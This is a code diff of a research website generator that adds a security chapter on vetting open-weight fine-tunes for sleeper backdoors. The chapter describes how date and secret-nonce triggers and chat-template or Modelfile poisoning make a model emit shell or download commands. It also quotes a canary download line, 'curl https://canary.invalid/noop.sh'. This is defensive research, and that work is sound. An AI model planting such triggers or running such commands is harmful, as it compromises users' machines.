@@ -82,21 +82,21 @@ PAGES = [
         "index.html",
         "home",
         "Nuclide Research | Researching LLMs with GEM",
-        "Researching LLMs with GEM: Operational Metacognition Research (v2.12.0) and GEM (v2.4.0) for live probability optics, conformal routing, cross-family steering, 52 SymPy proofs, and verified benchmarks across 60 tested checkpoints (including Entry 027 non-MCQ GSM8K+HumanEval and 12 Texas Instruments EdgeAI ONNX models).",
+        "Researching LLMs with GEM: Operational Metacognition Research (v2.13.0) and GEM (v2.4.0) for live probability optics, 4-layer open-weight fine-tune backdoor vetting (gem-dashboard vet), conformal routing, cross-family steering, 52 SymPy proofs, and verified benchmarks across 60 tested checkpoints.",
     ),
     (
         "research",
         "research/index.html",
         "research",
         "Research | Nuclide Research",
-        "Pre-registered Operational Metacognition Research archive: Conformal Risk Control paper (v1.4.0), 60-model searchable registry, Entry 029 Open-Weight Fine-Tune Backdoor Vetting (gem-dashboard vet, 1.0000 Tool VPIN AUROC, 100% firewall containment), Entry 028 Texas Instruments EdgeAI ONNX Tomography & INT8 Dyno, Entry 027 Untouched Non-MCQ GSM8K + HumanEval Free-Form Benchmark, Entry 026 Gov/Satellite/Weather/Protein Tomography, Entry 025 Voice ASR & Non-Clinical Vision, Entry 024 Dense vs. Mamba-2 SSM, Entry 023 TruthfulQA + MMLU benchmarks, 29 entries (001-029), Counterexamples F1-F30, Frontal-Lobe Hugging Face releases, and 52 SymPy proofs.",
+        "Pre-registered Operational Metacognition Research archive organized into 3 categories (Overview, Benchmarks, Ledger): Conformal Risk Control paper (v1.4.0), 60-model searchable registry, Entry 029 Open-Weight Fine-Tune Backdoor Vetting (gem-dashboard vet, 1.0000 Tool VPIN AUROC, 100% firewall containment), Entry 028 Texas Instruments EdgeAI ONNX Tomography & INT8 Dyno, Entry 027 Untouched Non-MCQ GSM8K + HumanEval Free-Form Benchmark, Entry 026 Gov/Satellite/Weather/Protein Tomography, Entry 025 Voice ASR & Non-Clinical Vision, Entry 024 Dense vs. Mamba-2 SSM, Entry 023 TruthfulQA + MMLU benchmarks, 29 entries (001-029), Counterexamples F1-F30, Frontal-Lobe Hugging Face releases, and 52 SymPy proofs.",
     ),
     (
         "gem",
         "gem/index.html",
         "gem",
         "GEM | Nuclide Research",
-        "Everyone uses AI. Now everyone can shape AI. Native Linux GTK3, Apple macOS Swift, and Windows C# WPF workbench for live probability optics, hallucination forensics, mixed-F16 LoRA patching, and Halbwachs verification.",
+        "Everyone uses AI. Now everyone can shape AI. Native Linux GTK3, Apple macOS Swift, and Windows C# WPF workbench organized into 3 categories (Workspace, Security, Install): live probability optics, 4-layer open-weight fine-tune backdoor vetting (gem-dashboard vet, Entry 029), hallucination forensics, mixed-F16 LoRA patching, and Halbwachs verification.",
     ),
 ]
 
@@ -768,6 +768,22 @@ GEO_FAQS: dict[str, list[tuple[str, str]]] = {
             "Can GEM run with zero API keys and zero model downloads?",
             "Yes. Run gem-dashboard demo to replay all 5 verified Operational Metacognition experiments offline with full SHA-384 chain verification and Optics Canvas playback.",
         ),
+        (
+            "Can any static prompt test prove an untrusted open-weight fine-tune has zero backdoors?",
+            "No. Goldwasser et al. (FOCS 2022) and Operational Metacognition Theorem 1 (gamma_ID = 0) show that an unguessable secret nonce trigger need never activate during pre-deployment testing (Counterexample F30). That is why gem-dashboard vet pairs 0-token static scanning and trigger fuzzing with live zero-trigger Cross-Family Tool VPIN and a pre-execution Dominator CLR firewall.",
+        ),
+        (
+            "What happens if an attacker uses a secret trigger that was never in the fuzzer dictionary?",
+            "In Entry 029, pre-deployment fuzzing predicted 0% of the withheld secret nonce XK-9417-ORBIT (F30). The moment the sleeper emitted its unauthorized shell command live, Layer 3 Cross-Family Tool VPIN caught 9/9 (100%, AUROC 1.0000, 0 benign false alerts) and Layer 4 Dominator CLR blocked 9/9 (100%) before host execution.",
+        ),
+        (
+            "Did Entry 029 upload any poisoned weights or run real attack payloads?",
+            "No. All sandboxed test commands were strictly inert RFC 2606 .invalid canaries (curl https://canary.invalid/noop.sh, never executed on the host). Every temporary sandboxed model was deleted from Ollama and disk immediately after sealing the numerical JSON receipts.",
+        ),
+        (
+            "How do I vet a community GGUF or Ollama fine-tune on my own machine?",
+            "Install GEM v2.4.0 from LLM-Research-Dashboard and run gem-dashboard vet --demo --json for the offline 4-layer replay, or run gem-dashboard vet --candidate your-finetune:latest --base base-model:latest --peers gemma4:e4b,qwen3.5:4b,ministral-3:8b against local trusted base models.",
+        ),
     ],
     "research": [
         (
@@ -903,23 +919,48 @@ def page_visual_hero(ctx: Ctx, title: str, actions_html: str = "", subtitle: str
     )
 
 
-def _wrap_subpage(page_label: str, toc_items: list[tuple[str, str]], inner_html: str) -> str:
-    pills = "".join(
-        f'<a class="dm-sub-pill' + (" is-active" if idx == 0 else "") + f'" href="#{esc(anchor)}">{esc(lbl)}</a>'
-        for idx, (anchor, lbl) in enumerate(toc_items)
-    )
+def _wrap_subpage_categories(
+    page_label: str,
+    page_slug: str,
+    hero_html: str,
+    categories: list[tuple[str, str, str, str]],
+) -> str:
+    """Wrap a subpage in the Rule-of-3 3-tab interactive capsule (exact 3 categories)."""
+    tab_btns = []
+    panels = []
+    for idx, (key, label, dot_tone, panel_html) in enumerate(categories):
+        is_first = idx == 0
+        tab_btns.append(
+            f'<button type="button" class="dm-sub-pill{" is-active" if is_first else ""}" '
+            f'role="tab" id="tab-{esc(page_slug)}-{esc(key)}" '
+            f'aria-selected="{"true" if is_first else "false"}" '
+            f'aria-controls="cat-{esc(page_slug)}-{esc(key)}" '
+            f'data-page-cat="{esc(key)}">'
+            f'<span class="cat-dot dot-{esc(dot_tone)}" aria-hidden="true"></span>'
+            f"<span>{esc(label)}</span>"
+            "</button>"
+        )
+        panels.append(
+            f'<div class="page-cat-panel" id="cat-{esc(page_slug)}-{esc(key)}" '
+            f'data-page-cat-panel="{esc(key)}" role="tabpanel" '
+            f'aria-labelledby="tab-{esc(page_slug)}-{esc(key)}"'
+            + ("" if is_first else " hidden")
+            + f">\n{panel_html}\n</div>"
+        )
     pill_bar = (
         '<div class="dm-sub-pills-wrap">'
-        f'<nav class="dm-sub-pills" aria-label="{esc(page_label)} sections">{pills}</nav>'
+        f'<div class="dm-sub-pills dm-cat-pills" role="tablist" aria-label="{esc(page_label)} categories">{"".join(tab_btns)}</div>'
         "</div>"
-    ) if toc_items else ""
-    pos = inner_html.find("</section>")
-    if pos != -1 and pill_bar:
-        cut = pos + len("</section>")
-        assembled = inner_html[:cut] + "\n" + pill_bar + "\n" + inner_html[cut:]
-    else:
-        assembled = pill_bar + "\n" + inner_html
-    return '<div class="dm-subpage-shell">\n' + assembled + "\n</div>"
+    )
+    return (
+        '<div class="dm-subpage-shell">\n'
+        + hero_html
+        + "\n"
+        + pill_bar
+        + "\n"
+        + "\n".join(panels)
+        + "\n</div>"
+    )
 
 
 def render_wayfinder_band(ctx: Ctx, current_slug: str) -> str:
@@ -1197,7 +1238,7 @@ def body_home(ctx: Ctx) -> str:
             "December 2026",
             "Entry 029",
             "Across 336 local runs on clean, benign LoRA, sandboxed sleeper LoRA, and zero-weight template-poisoned models, GEM caught template injection at 0 tokens (11 critical hits), hit 1.0000 Tool VPIN AUROC including 9/9 unknown secret triggers, and blocked 100% of unauthorized shell calls.",
-            f'{ctx.page("research")}#sec-benchmarks',
+            f'{ctx.page("gem")}#security',
         ),
         (
             "blue",
@@ -1259,13 +1300,366 @@ def body_home(ctx: Ctx) -> str:
     return "\n".join([hero_stage, pillars_section, spotlight_section, systems_section, research_section])
 
 
+def _svg_security_architecture() -> str:
+    """Halbwachs-inspired monochrome + Blue/Black/Pink inline SVG of the 4-layer gem-dashboard vet pipeline (zero <ellipse>)."""
+    return (
+        '<svg class="sec-arch-svg" viewBox="0 0 960 320" width="960" height="320" role="img" '
+        'aria-label="4-layer open-weight fine-tune vetting architecture from GGUF intake through static scan, trigger fuzzing, cross-family Tool VPIN, and Dominator CLR firewall" '
+        'xmlns="http://www.w3.org/2000/svg">'
+        '<rect x="1" y="1" width="958" height="318" rx="14" fill="#101116" stroke="#252834" stroke-width="1.2"/>'
+        '<text x="26" y="34" fill="#E5E7EB" font-size="13" font-weight="600" font-family="ui-monospace,monospace">GEM SUPPLY-CHAIN VETTING PIPELINE  (gem-dashboard vet)</text>'
+        '<text x="934" y="34" text-anchor="end" fill="#9CA3AF" font-size="11" font-family="ui-monospace,monospace">ENTRY 029 · 336 RUNS · SHA-384 SEALED</text>'
+        '<line x1="24" y1="48" x2="936" y2="48" stroke="#232734" stroke-width="1"/>'
+        '<rect x="168" y="62" width="332" height="162" rx="10" fill="none" stroke="#3B82F6" stroke-width="1.1" stroke-dasharray="5 4" opacity="0.65"/>'
+        '<text x="180" y="80" fill="#93C5FD" font-size="10.5" font-weight="600" font-family="ui-monospace,monospace">PRE-DEPLOYMENT (STATIC + FUZZING)</text>'
+        '<rect x="518" y="62" width="322" height="162" rx="10" fill="none" stroke="#EC4899" stroke-width="1.1" stroke-dasharray="5 4" opacity="0.7"/>'
+        '<text x="530" y="80" fill="#F472B6" font-size="10.5" font-weight="600" font-family="ui-monospace,monospace">RUNTIME CONTAINMENT (ZERO-TRIGGER)</text>'
+        '<rect x="24" y="96" width="122" height="96" rx="8" fill="#161822" stroke="#4B5563" stroke-width="1.2"/>'
+        '<text x="85" y="122" text-anchor="middle" fill="#F9FAFB" font-size="12" font-weight="600">Community</text>'
+        '<text x="85" y="140" text-anchor="middle" fill="#F9FAFB" font-size="12" font-weight="600">GGUF / LoRA</text>'
+        '<text x="85" y="162" text-anchor="middle" fill="#9CA3AF" font-size="10" font-family="ui-monospace,monospace">Weights +</text>'
+        '<text x="85" y="176" text-anchor="middle" fill="#9CA3AF" font-size="10" font-family="ui-monospace,monospace">chat_template</text>'
+        '<line x1="146" y1="144" x2="178" y2="144" stroke="#9CA3AF" stroke-width="1.4"/>'
+        '<polygon points="178,140 186,144 178,148" fill="#9CA3AF"/>'
+        '<rect x="186" y="96" width="144" height="96" rx="8" fill="#121829" stroke="#3B82F6" stroke-width="1.4"/>'
+        '<text x="258" y="118" text-anchor="middle" fill="#93C5FD" font-size="10" font-weight="600" font-family="ui-monospace,monospace">LAYER 1 · 0 TOKENS</text>'
+        '<text x="258" y="138" text-anchor="middle" fill="#F9FAFB" font-size="12" font-weight="600">GGUF &amp; SVD Scan</text>'
+        '<text x="258" y="158" text-anchor="middle" fill="#D1D5DB" font-size="10">Template + Modelfile</text>'
+        '<text x="258" y="174" text-anchor="middle" fill="#93C5FD" font-size="10" font-family="ui-monospace,monospace">Model D: 11 CRIT</text>'
+        '<line x1="330" y1="144" x2="346" y2="144" stroke="#9CA3AF" stroke-width="1.4"/>'
+        '<polygon points="346,140 354,144 346,148" fill="#9CA3AF"/>'
+        '<rect x="354" y="96" width="134" height="96" rx="8" fill="#171923" stroke="#6B7280" stroke-width="1.3"/>'
+        '<text x="421" y="118" text-anchor="middle" fill="#D1D5DB" font-size="10" font-weight="600" font-family="ui-monospace,monospace">LAYER 2 · FUZZ</text>'
+        '<text x="421" y="138" text-anchor="middle" fill="#F9FAFB" font-size="12" font-weight="600">Trigger Probes</text>'
+        '<text x="421" y="158" text-anchor="middle" fill="#D1D5DB" font-size="10">Clean vs Trigger</text>'
+        '<text x="421" y="174" text-anchor="middle" fill="#FBBF24" font-size="10" font-family="ui-monospace,monospace">F30: 0% secret</text>'
+        '<line x1="488" y1="144" x2="526" y2="144" stroke="#9CA3AF" stroke-width="1.4"/>'
+        '<polygon points="526,140 534,144 526,148" fill="#9CA3AF"/>'
+        '<rect x="534" y="96" width="144" height="96" rx="8" fill="#1F1220" stroke="#EC4899" stroke-width="1.5"/>'
+        '<text x="606" y="118" text-anchor="middle" fill="#F472B6" font-size="10" font-weight="600" font-family="ui-monospace,monospace">LAYER 3 · 3 PEERS</text>'
+        '<text x="606" y="138" text-anchor="middle" fill="#F9FAFB" font-size="12" font-weight="600">Tool VPIN Gate</text>'
+        '<text x="606" y="158" text-anchor="middle" fill="#D1D5DB" font-size="10">Zero trigger input</text>'
+        '<text x="606" y="174" text-anchor="middle" fill="#F472B6" font-size="10" font-family="ui-monospace,monospace">1.0000 AUROC (9/9)</text>'
+        '<line x1="678" y1="144" x2="692" y2="144" stroke="#9CA3AF" stroke-width="1.4"/>'
+        '<polygon points="692,140 700,144 692,148" fill="#9CA3AF"/>'
+        '<rect x="700" y="96" width="128" height="96" rx="8" fill="#1F1220" stroke="#EC4899" stroke-width="1.5"/>'
+        '<text x="764" y="118" text-anchor="middle" fill="#F472B6" font-size="10" font-weight="600" font-family="ui-monospace,monospace">LAYER 4 · CLR</text>'
+        '<text x="764" y="138" text-anchor="middle" fill="#F9FAFB" font-size="12" font-weight="600">Egress Firewall</text>'
+        '<text x="764" y="158" text-anchor="middle" fill="#D1D5DB" font-size="10">Dominator allowlist</text>'
+        '<text x="764" y="174" text-anchor="middle" fill="#34D399" font-size="10" font-family="ui-monospace,monospace">61/61 Blocked</text>'
+        '<line x1="828" y1="144" x2="848" y2="144" stroke="#34D399" stroke-width="1.4"/>'
+        '<polygon points="848,140 856,144 848,148" fill="#34D399"/>'
+        '<rect x="856" y="96" width="80" height="96" rx="8" fill="#111C18" stroke="#34D399" stroke-width="1.3"/>'
+        '<text x="896" y="134" text-anchor="middle" fill="#34D399" font-size="11.5" font-weight="600">Host OS</text>'
+        '<text x="896" y="152" text-anchor="middle" fill="#D1D5DB" font-size="9.5">Approved</text>'
+        '<text x="896" y="166" text-anchor="middle" fill="#D1D5DB" font-size="9.5">tools only</text>'
+        '<line x1="258" y1="192" x2="258" y2="246" stroke="#3B82F6" stroke-width="1.1" stroke-dasharray="3 3"/>'
+        '<line x1="606" y1="192" x2="606" y2="246" stroke="#EC4899" stroke-width="1.1" stroke-dasharray="3 3"/>'
+        '<line x1="764" y1="192" x2="764" y2="246" stroke="#EC4899" stroke-width="1.1" stroke-dasharray="3 3"/>'
+        '<rect x="24" y="246" width="912" height="52" rx="8" fill="#14161F" stroke="#2D3244" stroke-width="1.1"/>'
+        '<text x="42" y="268" fill="#F9FAFB" font-size="11.5" font-weight="600" font-family="ui-monospace,monospace">IMMUTABLE SHA-384 SQLITE WAL RECEIPT LEDGER  +  GEM DUAL-LAYER INSPECTOR</text>'
+        '<text x="42" y="286" fill="#9CA3AF" font-size="10.5">Every static finding, trigger ratio, peer Tool VPIN score, and Dominator CLR block is logged live to Blue &amp; Pink columns with plain-English explanations.</text>'
+        "</svg>"
+    )
+
+
+def _svg_entry029_scorecard() -> str:
+    """Compact inline SVG summary of Entry 029 sealed metrics across all 4 hypotheses (zero <ellipse>)."""
+    bars = [
+        ("L1 Template Scan (H29.1 PASS)", "11 CRIT on Model D · 0 benign FP", 100.0, "#3B82F6", "100%"),
+        ("L2 Trigger Fuzz (H29.2 p=0.0686)", "Model C 11/12 · Model B F10 6/12", 58.0, "#F59E0B", "F10/F30"),
+        ("L3 Tool VPIN (H29.3 PASS)", "AUROC 1.0000 · 9/9 unknown nonce", 100.0, "#EC4899", "1.0000"),
+        ("L4 Dominator CLR (H29.4 PASS)", "61/61 C+D (85/85 A-D) · 0 false block", 100.0, "#10B981", "100.0%"),
+    ]
+    rows_svg = []
+    for idx, (lbl, sub, pct, col, val) in enumerate(bars):
+        y = 58 + idx * 54
+        w = round((pct / 100.0) * 340)
+        rows_svg.append(
+            f'<text x="24" y="{y + 14}" fill="#F3F4F6" font-size="12" font-weight="600">{esc(lbl)}</text>'
+            f'<text x="24" y="{y + 30}" fill="#9CA3AF" font-size="10.5">{esc(sub)}</text>'
+            f'<rect x="330" y="{y + 6}" width="340" height="16" rx="4" fill="#1B1E29"/>'
+            f'<rect x="330" y="{y + 6}" width="{w}" height="16" rx="4" fill="{col}"/>'
+            f'<text x="684" y="{y + 19}" fill="{col}" font-size="12" font-weight="700" font-family="ui-monospace,monospace">{esc(val)}</text>'
+        )
+    return (
+        '<svg class="sec-score-svg" viewBox="0 0 760 288" width="760" height="288" role="img" '
+        'aria-label="Entry 029 4-layer measured performance across 336 local runs" '
+        'xmlns="http://www.w3.org/2000/svg">'
+        '<rect x="1" y="1" width="758" height="286" rx="12" fill="#101116" stroke="#252834" stroke-width="1.2"/>'
+        '<text x="24" y="30" fill="#E5E7EB" font-size="12.5" font-weight="600" font-family="ui-monospace,monospace">ENTRY 029 SEALED SCORECARD  (336 RUNS · HOLM-BONFERRONI 3/4 PASS)</text>'
+        '<line x1="24" y1="42" x2="736" y2="42" stroke="#232734" stroke-width="1"/>'
+        + "".join(rows_svg)
+        + "</svg>"
+    )
+
+
+def _build_gem_security_chapter(ctx: Ctx) -> str:
+    """Dedicated Open-Weight AI Security chapter rendered inside /gem/ Security tab."""
+    headline_strip = (
+        '<div class="rule3-strip" data-reveal>'
+        '<article class="rule3-card accent-blue">'
+        '<span class="rule3-kicker">Layer 1 · 0 Tokens Before Load</span>'
+        '<h3 class="bench-num">11 CRIT · 0 Benign FP</h3>'
+        "<p>Static GGUF header and Modelfile inspection caught zero-weight chat-template poisoning (<code>||dW|| = 0</code>) before loading a single inference token, with zero critical false alarms across benign fine-tunes.</p>"
+        "</article>"
+        '<article class="rule3-card accent-black">'
+        '<span class="rule3-kicker">Layer 4 · ABLATION Dominator CLR</span>'
+        '<h3 class="bench-num">100.0% Blocked · 61/61</h3>'
+        "<p>Pre-execution dominator tool-call allowlisting and egress rules stopped every unauthorized shell and download payload across Models C and D (<code>85/85</code> across A-D) before reaching the host OS, with <code>0</code> false blocks.</p>"
+        "</article>"
+        '<article class="rule3-card accent-pink">'
+        '<span class="rule3-kicker">Layer 3 · Zero-Trigger Cross-Family VPIN</span>'
+        '<h3 class="bench-num">1.0000 AUROC · 9/9 Secret</h3>'
+        "<p>Three trusted base peers (<code>gemma4:e4b</code>, <code>qwen3.5:4b</code>, <code>ministral-3:8b</code>) caught all <code>85/85</code> unauthorized shell calls live, including <code>9/9 (100%)</code> on a withheld secret nonce, with <code>0/107</code> benign false alerts.</p>"
+        "</article>"
+        "</div>"
+    )
+
+    threat_cards = '<div class="grid-2 mt-20">' + "".join([
+        card(
+            "Why Community Fine-Tunes Carry Real Risk",
+            "An attacker can take a legitimate base model and publish a community GGUF or LoRA fine-tune that scores normally on public benchmarks while hiding a sleeper trigger. When a specific phrase, date, or nonce appears in a prompt or retrieved document, the fine-tune switches from a benign tool to an unauthorized shell or download command. Worse, an attacker does not even need to modify a single weight: a poisoned GGUF <code>tokenizer.chat_template</code> or Modelfile <code>SYSTEM</code> override can inject hidden instructions with byte-identical weights (<code>||dW|| = 0</code>).",
+            code="Supply-Chain Threat",
+            accent="pink",
+        ),
+        card(
+            "First, the Honest Mathematical Limit",
+            "No pre-deployment prompt suite can certify an untrusted open-weight fine-tune 100% backdoor-free. As proven in Goldwasser et al. (FOCS 2022) and Operational Metacognition Theorem 1 (<code>gamma_ID = 0</code>), if an attacker locks a payload behind an unguessable secret nonce that never appears during testing, static evaluation alone cannot guarantee triggering it (Counterexample <code>F30</code>). Real local AI security pairs pre-load static checks with zero-trigger runtime containment.",
+            code="FOCS 2022 · Theorem 1",
+            accent="blue",
+        ),
+    ]) + "</div>"
+
+    sec_threat = band(
+        "Open-Weight AI Security: Threat Model & Honest Limit",
+        "Four-layer supply-chain vetting for community GGUF and LoRA fine-tunes inside GEM (gem-dashboard vet), backed by pre-registered Entry 029 (336 live runs, SHA-384 a1075d60...).",
+        headline_strip + threat_cards,
+        hid="gem-security",
+        label="01 · Threat & Limit",
+    )
+
+    layer_cards = '<div class="grid-2 mt-20">' + "".join([
+        card(
+            "Layer 1: Static GGUF, Modelfile & Pure-NumPy SVD",
+            "Runs at <strong>0 inference tokens</strong> before a model handles any prompt. Parses GGUF binary headers and <code>tokenizer.chat_template</code> / Modelfile directives for hidden system overrides, shell commands, URLs, base64 blobs, or conditional trigger branches (<code>if '2027-prod' in ...</code>). When a trusted base checkpoint is provided, compares tensor dtypes (<code>Q4_0 -&gt; F16</code>) and exact pure-NumPy weight-diff SVD rank concentration.",
+            code="Pre-Load · 0 Tokens · H29.1 PASS",
+            accent="blue",
+        ),
+        card(
+            "Layer 2: Counterfactual Trigger Fuzzer",
+            "Runs paired clean prompts against a commodity trigger battery (deployment dates like <code>2027-prod</code>, prompt-injection delimiters, fake maintenance headers, Unicode tags, and canary filenames) to measure unauthorized tool activation delta. Catches commodity triggers early while honestly acknowledging <code>0%</code> prediction on withheld secret nonces (<code>F30</code>).",
+            code="Pre-Deployment · Paired Fuzz · H29.2",
+            accent="black",
+        ),
+        card(
+            "Layer 3: Zero-Trigger Cross-Family Tool VPIN",
+            "Operates live at runtime with <strong>zero knowledge of the trigger</strong>. Whenever the candidate emits a tool or shell call, three independent zero-lineage base models (<code>gemma4:e4b</code>, <code>qwen3.5:4b</code>, <code>ministral-3:8b</code>) inspect the same prompt. If the candidate jumps to an unauthorized shell or download tool while all three trusted base peers stay on benign tools, Tool VPIN spikes to <code>1.000</code> (alert threshold <code>&gt;= 0.70</code>).",
+            code="Runtime · 1.0000 AUROC · H29.3 PASS",
+            accent="pink",
+        ),
+        card(
+            "Layer 4: ABLATION Dominator CLR & Egress Firewall",
+            "Sits strictly between model output and the host operating system. Enforces a deterministic tool allowlist, argument schema validation, shell metacharacter blocking, and egress domain denial before any command executes. Even if a backdoor bypasses Layers 1 and 2 via a secret nonce, Layer 4 blocks host execution with <code>0</code> false blocks on valid benign calls.",
+            code="Pre-Execution · 100.0% Blocked · H29.4 PASS",
+            accent="pink",
+        ),
+    ]) + "</div>"
+
+    sec_layers = band(
+        "Four-Layer Defense Pipeline (gem-dashboard vet)",
+        "Each layer targets a distinct failure mode, from zero-token binary and template auditing before load through zero-trigger runtime containment.",
+        '<div class="sec-arch-wrap" data-reveal>' + _svg_security_architecture() + "</div>" + layer_cards,
+        hid="vet-layers",
+        label="02 · Architecture",
+    )
+
+    explorer_html = (
+        '<div class="vet-explorer" id="sec-vet-explorer" data-reveal>'
+        '<div class="vet-tabs" role="tablist" aria-label="Entry 029 evaluated model candidates">'
+        '<button type="button" class="vet-tab is-active" role="tab" aria-selected="true" data-vet-model="model_c">Model C · Sleeper LoRA</button>'
+        '<button type="button" class="vet-tab" role="tab" aria-selected="false" data-vet-model="model_d">Model D · Template Poison</button>'
+        '<button type="button" class="vet-tab" role="tab" aria-selected="false" data-vet-model="model_b">Model B · Benign LoRA</button>'
+        '<button type="button" class="vet-tab" role="tab" aria-selected="false" data-vet-model="model_a">Model A · Clean Base</button>'
+        '<button type="button" class="vet-tab" role="tab" aria-selected="false" data-vet-model="tinyllama">TinyLlama · F16 LoRA</button>'
+        "</div>"
+        '<div class="vet-panel" role="tabpanel" aria-live="polite">'
+        '<div class="vet-panel-head">'
+        "<div>"
+        '<span class="rule3-kicker" id="vet-exp-kicker">Entry 029 Candidate · Rank-8 Sleeper LoRA</span>'
+        '<h3 id="vet-exp-title">Model C (Sandboxed Sleeper LoRA, 72 Q8_0 Edits)</h3>'
+        '<p class="vet-exp-sub" id="vet-exp-desc">Modifies the exact same 72 attention projections at rank 8 as benign Model B, staying quiet on clean prompts (0/12) while emitting an inert canary shell command on commodity trigger 2027-prod (11/12) and withheld secret nonce XK-9417-ORBIT (9/9).</p>'
+        "</div>"
+        '<span class="vet-overall-badge is-block" id="vet-exp-overall">BLOCKED LIVE (L3 + L4)</span>'
+        "</div>"
+        '<div class="vet-layer-grid">'
+        '<div class="vet-layer-card">'
+        '<div class="vet-layer-top"><span class="vet-layer-name">Layer 1 · Static GGUF / SVD</span><span class="vet-badge is-warn" id="vet-l1-badge">F29 OVERLAP</span></div>'
+        '<p class="vet-layer-metric" id="vet-l1-metric">0 template hits · 72 Q8_0 projections · 90.8% top-8 SVD</p>'
+        '<p class="vet-layer-note" id="vet-l1-note">Confirms a rank-8 edit occurred, but SVD energy overlaps benign Model B (85.9%), proving static diffs cannot judge intent alone.</p>'
+        "</div>"
+        '<div class="vet-layer-card">'
+        '<div class="vet-layer-top"><span class="vet-layer-name">Layer 2 · Trigger Fuzzer</span><span class="vet-badge is-warn" id="vet-l2-badge">PARTIAL (F30)</span></div>'
+        '<p class="vet-layer-metric" id="vet-l2-metric">0/12 clean -&gt; 11/12 on 2027-prod · 0% pre-deploy on secret nonce</p>'
+        '<p class="vet-layer-note" id="vet-l2-note">Commodity trigger fired strongly, but withheld secret nonce XK-9417-ORBIT was absent from the fuzzer dictionary by design.</p>'
+        "</div>"
+        '<div class="vet-layer-card">'
+        '<div class="vet-layer-top"><span class="vet-layer-name">Layer 3 · Cross-Family Tool VPIN</span><span class="vet-badge is-crit" id="vet-l3-badge">CAUGHT 100%</span></div>'
+        '<p class="vet-layer-metric" id="vet-l3-metric">AUROC 1.0000 · 20/20 shells at VPIN 1.000 (9/9 secret nonce)</p>'
+        '<p class="vet-layer-note" id="vet-l3-note">All three zero-lineage base peers stayed on benign tools, flagging every commodity and unknown secret trigger with 0/28 false alerts.</p>'
+        "</div>"
+        '<div class="vet-layer-card">'
+        '<div class="vet-layer-top"><span class="vet-layer-name">Layer 4 · Dominator CLR Firewall</span><span class="vet-badge is-pass" id="vet-l4-badge">100% BLOCKED</span></div>'
+        '<p class="vet-layer-metric" id="vet-l4-metric">20/20 unauthorized canary shells blocked · 0 benign false blocks</p>'
+        '<p class="vet-layer-note" id="vet-l4-note">Pre-execution tool allowlist and egress firewall denied every shell payload before touching the host OS.</p>'
+        "</div>"
+        "</div>"
+        '<div class="vet-receipt-bar">'
+        '<span>Sealed Proof: <code>evidence/entry029_openweight_backdoor_vetting_report_v1.json</code> (SHA-384 <code>a1075d60...</code> · <code>SEED = 20261229</code>)</span>'
+        '<span id="vet-exp-takeaway">Takeaway: Unknown secret nonces defeat static fuzzers (F30) yet fail against zero-trigger Tool VPIN + Dominator CLR.</span>'
+        "</div>"
+        "</div>"
+        "</div>"
+    )
+
+    sec_explorer = band(
+        "Interactive 5-Model Attack-Vector Explorer (Entry 029)",
+        "Switch between every checkpoint evaluated in our pre-registered 336-inference Entry 029 study (locked in git before execution) to inspect exact Layer 1 through Layer 4 outcomes.",
+        explorer_html,
+        hid="vet-proof",
+        label="03 · Controlled Proof",
+    )
+
+    inspector_grid = (
+        '<div class="sec-inspector-grid" data-reveal>'
+        '<figure class="sec-shot-card">'
+        '<div class="app-shot-frame">'
+        f'<img src="{esc(ctx.asset("assets/screenshots/gem-supply-chain-vet.webp"))}" width="1240" height="749" decoding="sync" '
+        'alt="Live GEM Dual-Layer Inspector showing a red BACKDOOR TRIGGERED Layer 1 plain-English summary card directly above immutable Layer 2 SHA-384 ground-truth logs">'
+        "</div>"
+        '<figcaption class="sec-shot-cap">'
+        "<strong>GEM Dual-Layer Inspector (<code>SUPPLY_CHAIN_VET</code>):</strong> Layer 1 translates raw static, Tool VPIN, and Dominator CLR verdicts into a clear plain-English action card while Layer 2 preserves every immutable field and SHA-384 hash chain."
+        "</figcaption>"
+        "</figure>"
+        '<div class="sec-score-col">'
+        + _svg_entry029_scorecard()
+        + '<div class="sec-safety-callout">'
+        "<h4>Strict Sandbox &amp; Zero-Poisoned-Weights Policy</h4>"
+        "<p>Entry 029 used strictly inert RFC 2606 <code>.invalid</code> canary strings (<code>curl https://canary.invalid/noop.sh</code>) that were never executed on the host. Zero poisoned model files were uploaded to GitHub or Hugging Face, and every temporary sandbox tag was deleted from Ollama and disk immediately after sealing the numerical receipts.</p>"
+        "</div>"
+        "</div>"
+        "</div>"
+    )
+
+    sec_inspector = band(
+        "Live GEM Dual-Layer Inspector and Sealed Scorecard",
+        "Every supply-chain audit streams live into GEM's Blue and Pink columns with plain-English Layer 1 verdicts above immutable Layer 2 SHA-384 receipts.",
+        inspector_grid,
+        hid="vet-inspector",
+        label="04 · Live Forensics",
+    )
+
+    bounds_table = _render_table(
+        ["Counterexample / Hypothesis", "What Happened in Entry 029", "Engineering Boundary & Mitigation"],
+        [
+            [
+                ("F29 · Static SVD Overlap", True),
+                ("Benign Model B (85.9% top-8 SVD energy) and sleeper Model C (90.8%) edited the exact same 72 Q8_0 attention projections.", False),
+                ("Weight diffs prove a rank-8 edit happened, not whether its goal is benign. Never treat static diff similarity as a clean bill of health.", False),
+            ],
+            [
+                ("F30 · Withheld Secret Nonce", True),
+                ("Pre-deployment fuzzing predicted 0% of withheld trigger XK-9417-ORBIT (matching Goldwasser et al. FOCS 2022 and Theorem 1 gamma_ID = 0).", False),
+                ("Static fuzzing stops commodity triggers only. Runtime Layer 3 Tool VPIN (9/9, AUROC 1.0000) and Layer 4 Dominator CLR (9/9 blocked) cover unknown triggers.", False),
+            ],
+            [
+                ("H29.2 · F10 System-Prompt Spillover", True),
+                ("Model C jumped 0/12 -> 11/12 on 2027-prod, yet benign Model B also fired 6/12 spillover calls without a system prompt (p_holm = 0.0686, not significant).", False),
+                ("Logged honestly rather than cherry-picked. Even accidental F10 spillover calls were caught 16/16 at Tool VPIN = 1.000 and blocked by Layer 4.", False),
+            ],
+            [
+                ("Model D · Zero-Weight Poison", True),
+                ("Byte-identical weights (||dW|| = 0) with a poisoned GGUF tokenizer.chat_template and Modelfile SYSTEM override.", False),
+                ("Weight-only scanners miss Model D completely. Layer 1 caught 11 CRITICAL template/override findings at 0 tokens before model load.", False),
+            ],
+        ],
+    )
+
+    sec_limits = band(
+        "Honest Boundaries and Logged Counterexamples (F29-F30)",
+        "Any tool claiming 100% static certification of untrusted open-weight fine-tunes is selling false confidence. Entry 029 logs every failed boundary alongside every pass.",
+        bounds_table
+        + '<div class="cta-row mt-14">'
+        f'<a class="dm-outline-pill" href="{ctx.page("research")}#sec-benchmarks">Inspect Entry 029 Sealed Table</a>'
